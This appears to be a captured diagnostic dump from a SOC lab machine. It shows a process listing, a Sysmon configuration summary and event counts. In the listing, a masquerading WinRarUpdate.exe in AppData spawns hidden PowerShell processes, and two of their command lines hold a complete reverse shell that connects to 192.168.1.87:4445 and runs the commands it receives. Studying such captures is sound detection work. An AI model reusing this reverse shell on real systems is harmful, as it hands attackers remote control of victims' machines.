+CommandLine     : "C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe" -NoExit -ExecutionPolicy Bypass -Command net use Z: \\VBOXSVR\nta 2>$null; & Z:\w3_scan_capture.ps1 
+
+ProcessId       : 9624
+ParentProcessId : 9132
+Name            : WinRarUpdate.exe
+CreationDate    : 12/3/2026 10:42:41 AM
+ExecutablePath  : C:\Users\Soso\AppData\Roaming\Microsoft\Windows\WinRarUpdate.exe
+CommandLine     : "C:\Users\Soso\AppData\Roaming\Microsoft\Windows\WinRarUpdate.exe" 
+
+ProcessId       : 4680
+ParentProcessId : 9692
+Name            : WinRarUpdate.exe
+CreationDate    : 12/3/2026 10:42:46 AM
+ExecutablePath  : C:\Users\Soso\AppData\Roaming\Microsoft\Windows\WinRarUpdate.exe
+CommandLine     : "C:\Users\Soso\AppData\Roaming\Microsoft\Windows\WinRarUpdate.exe" 
+
+ProcessId       : 11272
+ParentProcessId : 9624
+Name            : powershell.exe
+CreationDate    : 12/3/2026 10:42:57 AM
+ExecutablePath  : C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe
+CommandLine     : powershell.exe -WindowStyle Hidden -ExecutionPolicy Bypass -Command "while($true){try{$c=New-Object Net.Sockets.TCPClient('192.168.1.87',4445);$s=$c.GetStream();[byte[]]$b=0..65535|%%{0};while(($i=$s.Read($b,0,$b.Length))-ne 0){$d=([text.encoding]::ASCII).GetString($b,0,$i);$r=(iex $d 2>&1|Out-String);$rb=([text.encoding]::ASCII).GetBytes($r);$s.Write($rb,0,$rb.Length);$s.Flush()}$c.Close()}catch{};Start-Sleep 30}"
+
+ProcessId       : 9860
+ParentProcessId : 4680
+Name            : powershell.exe
+CreationDate    : 12/3/2026 10:43:02 AM
+ExecutablePath  : C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe
+CommandLine     : powershell.exe -WindowStyle Hidden -ExecutionPolicy Bypass -Command "while($true){try{$c=New-Object Net.Sockets.TCPClient('192.168.1.87',4445);$s=$c.GetStream();[byte[]]$b=0..65535|%%{0};while(($i=$s.Read($b,0,$b.Length))-ne 0){$d=([text.encoding]::ASCII).GetString($b,0,$i);$r=(iex $d 2>&1|Out-String);$rb=([text.encoding]::ASCII).GetBytes($r);$s.Write($rb,0,$rb.Length);$s.Flush()}$c.Close()}catch{};Start-Sleep 30}"
+
+ProcessId       : 11072
+ParentProcessId : 4272
+Name            : powershell.exe
+CreationDate    : 12/3/2026 11:01:40 AM
+ExecutablePath  : C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe
+CommandLine     : "C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe" 
+
+ProcessId       : 8764
+ParentProcessId : 11924
+Name            : OneDrive.Sync.Service.exe
+CreationDate    : 12/3/2026 11:30:54 AM
+ExecutablePath  : C:\Users\Soso\AppData\Local\Microsoft\OneDrive\26.212.1029.0006\OneDrive.Sync.Service.exe
+CommandLine     : "C:\Users\Soso\AppData\Local\Microsoft\OneDrive\26.212.1029.0006\OneDrive.Sync.Service.exe" /silentConfig
+
+
+
+
+== Sysmon config summary
+C:\Windows\Sysmon64.exe
+Sysmon64.exe : 
+At Z:\collect_victim_state.ps1:50 char:120
++ ...  1); $s.PathName; if ($s) { & ($s.PathName.Trim('"')) -c 2>&1 | Selec ...
++                                 ~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~
+    + CategoryInfo          : NotSpecified: (:String) [], RemoteException
+    + FullyQualifiedErrorId : NativeCommandError
+ 
+
+ 
+ S y s t e m   M o n i t o r   v 1 5 . 2 2   -   S y s t e m   a c t i v i t y   m o n i t o r 
+ 
+ B y   M a r k   R u s s i n o v i c h   a n d   T h o m a s   G a r n i e r 
+ 
+ C o p y r i g h t   ( C )   2 0 1 4 - 2 0 2 6   M i c r o s o f t   C o r p o r a t i o n 
+ 
+ U s i n g   l i b x m l 2 .   l i b x m l 2   i s   C o p y r i g h t   ( C )   1 9 9 8 - 2 0 1 2   D a n i e l   V e i l l a r d .   A l l   R i g h t s   R e s e r v e d . 
+ 
+ S y s i n t e r n a l s   -   w w w . s y s i n t e r n a l s . c o m 
+ 
+ 
+ 
+ C u r r e n t   c o n f i g u r a t i o n : 
+ 
+   -   S e r v i c e   n a m e :                                     S y s m o n 6 4 
+ 
+   -   D r i v e r   n a m e :                                       S y s m o n D r v 
+ 
+   -   C o n f i g   f i l e :                                       C : \ U s e r s \ S o s o \ D o c u m e n t s \ s y s m o n c o n f i g - s o c - l a b . x m l 
+ 
+   -   C o n f i g   h a s h :                                       S H A 2 5 6 = A 3 1 9 5 C 4 E 7 D F 4 C 2 8 5 D 4 5 F 2 8 B B 9 F 0 0 4 9 F 9 8 1 6 B 7 3 D 8 8 2 B C B B B 8 1 E 4 8 F E F 4 0 6 C 7 1 E F 1 
+ 
+ 
+ 
+   -   H a s h i n g A l g o r i t h m s :                           S H A 2 5 6 
+ 
+   -   N e t w o r k   c o n n e c t i o n :                         e n a b l e d 
+ 
+   -   A r c h i v e   D i r e c t o r y :                           - 
+ 
+   -   I m a g e   l o a d i n g :                                   e n a b l e d 
+ 
+   -   C R L   c h e c k i n g :                                     e n a b l e d 
+ 
+   -   D N S   l o o k u p :                                         e n a b l e d 
+ 
+ 
+ 
+ R u l e   c o n f i g u r a t i o n   ( v e r s i o n   4 . 9 0 ) : 
+ 
+   -   P r o c e s s C r e a t e                                             o n m a t c h :   e x c l u d e       c o m b i n e   r u l e s   u s i n g   ' A n d ' 
+ 
+   -   N e t w o r k C o n n e c t                                           o n m a t c h :   e x c l u d e       c o m b i n e   r u l e s   u s i n g   ' A n d ' 
+ 
+   -   I m a g e L o a d                                                     o n m a t c h :   e x c l u d e       c o m b i n e   r u l e s   u s i n g   ' A n d ' 
+ 
+   -   C r e a t e R e m o t e T h r e a d                                   o n m a t c h :   e x c l u d e       c o m b i n e   r u l e s   u s i n g   ' A n d ' 
+ 
+   -   P r o c e s s A c c e s s                                             o n m a t c h :   e x c l u d e       c o m b i n e   r u l e s   u s i n g   ' A n d ' 
+ 
+   -   F i l e C r e a t e                                                   o n m a t c h :   e x c l u d e       c o m b i n e   r u l e s   u s i n g   ' A n d ' 
+ 
+   -   R e g i s t r y E v e n t                                             o n m a t c h :   e x c l u d e       c o m b i n e   r u l e s   u s i n g   ' A n d ' 
+ 
+   -   D n s Q u e r y                                                       o n m a t c h :   e x c l u d e       c o m b i n e   r u l e s   u s i n g   ' A n d ' 
+ 
+ 
+== Top Sysmon event IDs in the last 2000 events
+
+Count Name
+----- ----
+ 1741 12  
+  220 10  
+   37 7   
+    1 22  
+    1 1   
+
+
+
+
+Count Name                                                                                                     
+----- ----                                                                                                     
+  526 C:\Windows\System32\VBoxService.exe                                                                      
+  309 C:\Windows\system32\svchost.exe                                                                          
+  113 C:\Windows\system32\wbem\wmiprvse.exe                                                                    
+   63 C:\Program Files (x86)\Microsoft\Copilot\Application\copilotapp.exe                                      
+   60 C:\Program Files (x86)\Microsoft\Edge\Application\msedge.exe                                             
+   37 C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe                                                
+   34 C:\Windows\SystemApps\Microsoft.Windows.Search_cw5n1h2txyewy\SearchApp.exe                               
+   34 C:\Windows\SystemApps\Microsoft.Windows.StartMenuExperienceHost_cw5n1h2txyewy\StartMenuExperienceHost.exe
+   34 C:\Windows\SystemApps\ShellExperienceHost_cw5n1h2txyewy\ShellExperienceHost.exe                          
+   34 C:\Windows\SystemApps\MicrosoftWindows.Client.CBS_cw5n1h2txyewy\TextInputHost.exe                        
+
+
+
+== Clock at end: 2026-12-03 11:34:06.111
